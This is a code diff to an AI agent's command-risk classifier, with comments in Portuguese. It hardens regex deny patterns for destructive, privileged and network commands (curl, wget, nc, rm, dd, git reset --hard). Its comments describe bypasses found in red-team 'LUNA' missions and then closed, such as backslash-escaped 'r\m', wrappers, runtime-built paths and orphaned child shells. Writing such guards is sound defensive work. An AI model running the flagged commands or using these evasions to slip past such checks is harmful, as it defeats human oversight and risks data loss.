@@ -8,7 +8,9 @@ import json
 import os
 import re
 import shlex
+import signal
 import subprocess
+import sys
 from dataclasses import dataclass, field
 from pathlib import Path
 from typing import Any, Callable, Optional
@@ -97,13 +99,15 @@ _DESTRUCTIVE = re.compile(
     r'|\bmv\s+[^;|&]*?\s/(?:etc|usr|bin|sbin|boot|lib|lib64|var|opt|root|srv|home)\b'  # mv sobre path de sistema
     r'|-delete\b|--delete\b'                          # find -delete / rsync --delete
     r'|-exec\s+\S*\b(rm|shred|dd|mv|unlink)\b'         # find -exec rm ...
-    r'|git\s+clean\b|git\s+reset\s+--hard|git\s+checkout\s+--\s'
+    r'|git\s+(?:-\S+(?:\s+[^-\s]\S*)?\s+)*(?:clean\b|reset\b[^;&|]*--hard\b'
+    r'|checkout\b[^;&|]*(?:\s--\s|\s\.(?:\s|$)|\s-f\b)|restore\b|stash\s+(?:drop|clear)\b'
+    r'|branch\s+-D\b|push\b[^;&|]*(?:--force|\s-f\b))'
     r'|>\s*/(?!dev/null\b)'                           # redirect a sobrescrever path absoluto
     # (2>/dev/null é inofensivo e onipresente — não é destructive)
     r'|os\.remove|os\.unlink|\.unlink\(',               # apagar via python -c
     re.I)
 _PRIVILEGED = re.compile(r'\b(sudo|doas|su |pkexec|systemctl\s+(?:start|stop|restart|try-restart|reload|enable|disable|mask|unmask|kill|reset-failed|set-default|isolate)|service\s+\S+\s+(?:start|stop|restart)|pacman|yay|paru|apt|apt-get|dnf|podman|docker|mount|umount|chown|chmod|useradd|usermod|passwd|modprobe|iptables|nft|nftables|ufw|firewall-cmd|ip\s+link\s+set|ip\s+route\s+(?:add|del|change)|wg|parted|blkid|swapon|swapoff|sysctl|crontab|kill|killall|pkill)\b', re.I)
-_EXTERNAL = re.compile(r'\b(curl|wget|scp|sftp|rsync|nc|ncat|netcat|ssh|telnet|git\s+push|npm\s+publish|pip\s+install|pip3\s+install|cargo\s+publish|uv\s+publish|ollama\s+pull|helm\s+install)\b', re.I)
+_EXTERNAL = re.compile(r'\b(curl|wget|scp|sftp|rsync|nc|ncat|netcat|ssh|telnet|git\s+push|npm\s+publish|pip[\d.]*\s+(?:-\S+\s+)*install|pipx|npm\s+(?:i|install|add|ci)|yarn\s+add|pnpm\s+(?:add|install|i)|uv\s+(?:add|sync|tool\s+install|pip\s+install)|cargo\s+install|gem\s+install|go\s+(?:install|get)|cargo\s+publish|uv\s+publish|ollama\s+pull|helm\s+install)\b', re.I)
 # intérpretes/avaliação arbitrária: qualquer "python <ficheiro>"/"bash <ficheiro>"/
 # "eval"/"bash -c" executa código arbitrário sem classificação estática fiável ->
 # risco dinâmico não-fiável -> PRIVILEGED (confirmação). Inclui heredocs (shell
@@ -121,6 +125,25 @@ _INTERPRETER = re.compile(
     r'|`[^`]+`'                                   # command substitution `...`
     r'|<\(',                                      # process substitution <(...)
     re.I)
+# wrappers que executam o comando seguinte: o primeiro token não diz o que corre
+# (`env python3 x`, `timeout 5 sh`, `xargs sh`), e `./x` corre um executável local
+_WRAPPER = re.compile(
+    r'^\s*(?:env|timeout|nice|ionice|nohup|xargs|stdbuf|setsid|exec|command|time'
+    r'|chroot|unshare|flock|parallel|watch)\b', re.I)
+_INTERP_WORD = re.compile(r'\b(?:python3?|pypy3?|node|deno|bun|perl|ruby|php|bash|sh|zsh|fish'
+                          r'|dash|ksh)\b', re.I)
+# `./x` corre um executável local; `$CMD` corre o que a variável contiver
+_OPAQUE_EXEC = re.compile(r'(?:^|[;&|]\s*)(?:\./|\$)')
+# um comando "read-only-looking" deixa de o ser se encadear outro comando ou se o
+# próprio utilitário executar/escrever (find -exec, awk system(), sed w/e, tree -o)
+_NOT_READONLY = re.compile(
+    r'(?<![>&])&(?!>)|[`\n]|\$\(|-(?:exec|execdir|ok|okdir|fprint\w*|fls|delete)\b|\bsystem\s*\('
+    r'|\bgetline\b|--output\b|\btree\b[^;&|]*\s-o\b|--vacuum|--flush'
+    r'|\bsed\b[^;&|]*?(?:\d|\$|/|\s|;|\})[ew](?:\s|$|;|\})', re.I)
+# escrita cujo alvo pode estar FORA do workspace: caminho absoluto, `~`, variável
+# de ambiente ou `..`. O guard de `_run` só vê `../` literal; `~`, `$PWD/..` e
+# `cp x /abs` passavam como SAFE_WRITE (ALLOW) em STANDARD.
+_ESCAPE = re.compile(r'(?:^|[\s=:(<>,])(?:~|\$|/(?!dev/(?:null|stdout|stderr)\b))|\.\.', re.I)
 _READONLY = re.compile(r'^\s*(ls|cat|head|tail|grep|rg|find|fd|wc|stat|file|pwd|echo|which|type|tree|git\s+(status|log|diff|show|branch)|python3?\s+-m\s+py_compile|ruff\s+check|mypy|sed\s+-n|awk|du|df|free|ps|id|whoami|hostname|uname|uptime|lscpu|lsblk|ip\s+(addr|a|link|route)\s*$|ss\s+-|journalctl(?!\s+--rotate)|systemctl\s+(status|list-units|list-unit-files|is-active|is-enabled|show)\b)\b')
 # side-effect de escrita via shell — redirect (>, >>, 2>, 2>>, &>; exclui >&N e
 # /dev/null, que não persistem nada) ou `tee`. Procura no comando INTEIRO, não
@@ -141,6 +164,31 @@ _WRITE_REDIRECT = re.compile(r'>{1,2}\s*(?!&\d\b|\s*/dev/null\b)\S|\btee\b', re.
 _WRITE_COMMAND = re.compile(r'\b(cp|mv|mkdir|touch|ln|install)\b|\bsed\s+-i\b', re.I)
 
 
+def _wrapped_risk(probe: str) -> RiskLevel | None:
+    """Risco do comando que um wrapper (`env`, `timeout`, `xargs`, ...) executa.
+    O wrapper nunca baixa o risco do que corre. À cabeça, o comando interior é
+    classificado como qualquer outro (`timeout 60 python3 -m pytest`); um
+    intérprete a meio (`xargs -I{} python3 x`) ou wrapper encadeado é execução
+    opaca (PRIVILEGED)."""
+    pior = None
+    for seg in re.split(r'&&|\|\||[;|]', probe):
+        m = _WRAPPER.match(seg)
+        if not m:
+            continue
+        resto = seg[m.end():].split()
+        while resto and (resto[0].startswith("-") or "=" in resto[0]
+                         or re.fullmatch(r'\d+(?:\.\d+)?[smhd]?|[A-Z]+', resto[0])):
+            resto.pop(0)
+        dentro = " ".join(resto)
+        if not dentro or _INTERP_WORD.search(dentro, 1) or _WRAPPER.match(dentro):
+            r = RiskLevel.PRIVILEGED
+        else:
+            r = max(RiskLevel.SAFE_WRITE, classify_command(dentro), key=lambda x: x.rank)
+        if pior is None or r.rank > pior.rank:
+            pior = r
+    return pior
+
+
 def classify_command(cmd: str) -> RiskLevel:
     """Resolução por RANK: um comando que toque vários vectores fica classificado
     pelo mais grave (ex.: 'wget http://x/p | sh' -> EXTERNAL, não PRIVILEGED).
@@ -149,6 +197,7 @@ def classify_command(cmd: str) -> RiskLevel:
     falso-positivos possíveis (ex.: mensagem de commit com a palavra "rm") pedem
     confirmação — fail-safe aceitável."""
     probe = (cmd or "").replace("'", "").replace('"', "")
+    probe = re.sub(r'\\(.)', r'\1', probe)   # em bash, r\m == rm
     levels = []
     if _DESTRUCTIVE.search(probe):
         levels.append(RiskLevel.DESTRUCTIVE)
@@ -156,8 +205,11 @@ def classify_command(cmd: str) -> RiskLevel:
         levels.append(RiskLevel.EXTERNAL)
     if _INTERPRETER.search(probe):
         levels.append(RiskLevel.PRIVILEGED)
-    if _PRIVILEGED.search(probe):
+    if _PRIVILEGED.search(probe) or _OPAQUE_EXEC.search(probe):
         levels.append(RiskLevel.PRIVILEGED)
+    embrulhado = _wrapped_risk(probe)
+    if embrulhado is not None and embrulhado.rank > RiskLevel.SAFE_WRITE.rank:
+        levels.append(embrulhado)
     if levels:
         return max(levels, key=lambda r: r.rank)
     # sem vector de alto risco: side effect de escrita (redirect/tee) vence um
@@ -165,10 +217,14 @@ def classify_command(cmd: str) -> RiskLevel:
     # "cat f | tee f2" não são leitura só por começarem por cat/echo (achado
     # da missão LUNA M3: classify_command só olhava ao primeiro token).
     if _WRITE_REDIRECT.search(probe) or _WRITE_COMMAND.search(probe):
-        return RiskLevel.SAFE_WRITE
-    if _READONLY.match(cmd.strip()):
+        return RiskLevel.DESTRUCTIVE if _ESCAPE.search(probe) else RiskLevel.SAFE_WRITE
+    # cadeia (`a && b`, `a | b`, `a; b`) só é leitura se TODOS os segmentos o forem
+    segmentos = [x.strip() for x in re.split(r'&&|\|\||[;|]', probe)]
+    if all(x and _READONLY.match(x) and not _NOT_READONLY.search(x) for x in segmentos):
         return RiskLevel.READ_ONLY
-    return RiskLevel.SAFE_WRITE
+    # efeito desconhecido (tar, unzip, git, ...): com alvo possivelmente fora do
+    # workspace não é escrita local
+    return RiskLevel.DESTRUCTIVE if _ESCAPE.search(probe) else RiskLevel.SAFE_WRITE
 
 
 # ---------------------------------------------------------------------------
@@ -219,6 +275,15 @@ def _find_files(args: dict, ctx: ToolContext) -> tuple[bool, str, str]:
     return True, "\n".join(r.stdout.splitlines()[:200]), ""
 
 
+def _morre_com_o_pai() -> None:
+    """No filho, antes do exec: SIGKILL quando o agente morre. Sem isto, um
+    `kill -9` ao agente deixava o shell do `run` vivo, e o efeito acontecia
+    DEPOIS de o resume ter fechado o passo como interrompido (FAILED)."""
+    if sys.platform.startswith("linux"):
+        import ctypes
+        ctypes.CDLL(None, use_errno=True).prctl(1, signal.SIGKILL)   # PR_SET_PDEATHSIG
+
+
 def _run(args: dict, ctx: ToolContext) -> tuple[bool, str, str]:
     cmd = args["command"]
     # Bypass fechado (achado da missão LUNA M2): `write_file` recusa conteúdo
@@ -264,7 +329,8 @@ def _run(args: dict, ctx: ToolContext) -> tuple[bool, str, str]:
                                 f"não é permitido (usa um caminho dentro do workspace)")
     try:
         r = subprocess.run(cmd, shell=True, cwd=str(ctx.working_directory),
-                           capture_output=True, text=True, timeout=ctx.timeout)
+                           capture_output=True, text=True, timeout=ctx.timeout,
+                           preexec_fn=_morre_com_o_pai)
     except subprocess.TimeoutExpired:
         return False, "", f"timeout ({ctx.timeout}s)"
     # O returncode é a única evidência estrutural que distingue um `pytest`
@@ -395,11 +461,17 @@ def _data_query(args: dict, ctx: ToolContext) -> tuple[bool, str, str]:
         r = subprocess.run(
             [str(duckdb_py), "-c",
              "import duckdb,sys,json; con=duckdb.connect(); con.execute('SET threads TO 4'); "
+             # caminhos construídos em runtime (chr(47)||'etc'...) escapam à validação textual:
+             # o próprio DuckDB confina o I/O ao workspace e não carrega extensões (httpfs)
+             "con.execute('SET allowed_directories=$1', [[sys.argv[2]]]); "
+             "con.execute('SET autoinstall_known_extensions=false'); "
+             "con.execute('SET autoload_known_extensions=false'); "
+             "con.execute('SET enable_external_access=false'); con.execute('SET lock_configuration=true'); "
              "r=con.execute(sys.argv[1]); print(json.dumps({'cols':[d[0] for d in r.description]," 
-             "'rows':r.fetchmany(200)}))", query],
+             "'rows':r.fetchmany(200)}))", query, str(ctx.working_directory.resolve())],
             capture_output=True, text=True, timeout=ctx.timeout, cwd=str(ctx.working_directory))
         if r.returncode != 0:
-            return False, "", f"duckdb: {(r.stderr or 'erro desconhecido').strip()[:400]}"
+            return False, "", f"duckdb: {([l for l in (r.stderr or '').splitlines() if 'Error' in l or 'Exception' in l] or ['erro desconhecido'])[-1][:400]}"
         d = json.loads(r.stdout.strip().splitlines()[-1])
         lines = [" | ".join(d["cols"])]
         lines += [" | ".join(str(c) for c in row) for row in d["rows"]]
@@ -522,4 +594,10 @@ def effective_risk(spec: ToolSpec, args: dict) -> RiskLevel:
     """Risco efetivo: para `run`, classifica o comando; senão o risco declarado."""
     if spec.name == "run":
         return classify_command(str(args.get("command", "")))
+    # sectools: `extra` são flags livres (`clamscan --remove=yes --log=/fora`
+    # apagava e escrevia fora do workspace com risco READ_ONLY). O efeito não é
+    # classificável estaticamente: confirma, como um intérprete.
+    if ("extra" in (spec.input_schema or {}) and args.get("extra")
+            and spec.risk_level.rank < RiskLevel.PRIVILEGED.rank):
+        return RiskLevel.PRIVILEGED
     return spec.risk_level
